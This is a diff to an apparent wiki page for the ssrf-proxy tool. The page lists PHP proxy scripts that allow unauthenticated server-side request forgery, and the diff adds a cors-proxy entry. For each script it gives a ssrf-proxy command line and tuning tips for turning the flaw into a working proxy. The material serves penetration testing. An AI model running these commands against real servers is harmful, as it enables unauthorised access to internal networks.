@@ -5,13 +5,14 @@ This section contains SSRF Proxy usage patterns for known SSRF vulnerabilities.
 * [[php-simple-proxy|Vulnerable-Software#php-simple-proxy]]
 * [[php-json-proxy|Vulnerable-Software#php-json-proxy]]
 * [[miniProxy|Vulnerable-Software#miniproxy]]
+* [[cors-proxy|Vulnerable-Software#cors-proxy]]
 * [[GeoNode|Vulnerable-Software#geonode]]
 
 ***
 
 ### PHProxy
 
-[PHProxy](https://sourceforge.net/projects/poxy/) (aka Poxy) is a web HTTP proxy written in PHP. The index.php file allows unauthenticted users to perform SSRF.
+[PHProxy](https://sourceforge.net/projects/poxy/) (aka Poxy) is a web HTTP proxy written in PHP. The index.php file does not require authentication and allows users to perform SSRF.
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
@@ -29,7 +30,7 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 
 ### Glype
 
-[Glype](https://www.glype.com/) is a web-based proxy script written in PHP. The browse.php file allows unauthenticated users to perform SSRF.
+[Glype](https://www.glype.com/) is a web-based proxy script written in PHP. The browse.php file does not require authentication and allows users to perform SSRF.
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
@@ -47,7 +48,7 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 
 ### php-simple-proxy
 
-[php-simple-proxy](https://github.com/cowboy/php-simple-proxy/) is a simple PHP proxy which allows websites to bypass the same origin policy. The ba-simple-proxy.php file allows unauthenticated users to perform SSRF.
+[php-simple-proxy](https://github.com/cowboy/php-simple-proxy/) is a simple proxy written in PHP which allows websites to bypass the same origin policy. The ba-simple-proxy.php file does not require authentication and allows users to perform SSRF.
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
@@ -67,7 +68,7 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 
 ### php-json-proxy
 
-[php-json-proxy](https://github.com/maanas/php-json-proxy/) is a simple PHP proxy which allows websites to bypass the same origin policy. The JsonProxy.php file allows unauthenticated users to perform SSRF.
+[php-json-proxy](https://github.com/maanas/php-json-proxy/) is a simple proxy written in PHP which allows websites to bypass the same origin policy. The JsonProxy.php file does not require authentication and allows users to perform SSRF.
 
 
 ```sh
@@ -88,7 +89,7 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 
 ### miniProxy
 
-[miniProxy](https://github.com/joshdick/miniProxy) is a web-based proxy script written in PHP. The miniProxy.php file allows unauthenticted users to perform SSRF.
+[miniProxy](https://github.com/joshdick/miniProxy) is a web-based proxy script written in PHP. The miniProxy.php file does not require authentication and allows users to perform SSRF.
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
@@ -100,6 +101,22 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 * `--guess-status` can be used as the proxy returns the response.
 * `--auth-to-uri` can be used as the proxy supports authentication in URLs.
 * `--match '\}\)\(\);</script>(.+)'` should be used to extract the response.
+
+
+### cors-proxy
+
+[cors-proxy](https://github.com/sbsz/cors-proxy) is a simple proxy written in PHP which allows websites to bypass the same origin policy. The index.php file does not require authentication and allows users to perform SSRF.
+
+```sh
+$ ssrf-proxy --guess-mime --guess-status --ask-password
+  --body-to-uri --cookies-to-uri
+  --rules urlencode
+  --url "http://172.16.191.133/cors-proxy/index.php?get=xxURLxx"
+```
+
+* The proxy returns the response, so `--guess-status` can be used.
+* `--auth-to-uri` can be used as the proxy supports authentication in URLs.
+* The default `--match` is sufficient as the response body contains only the HTTP response.
 
 
 ### GeoNode
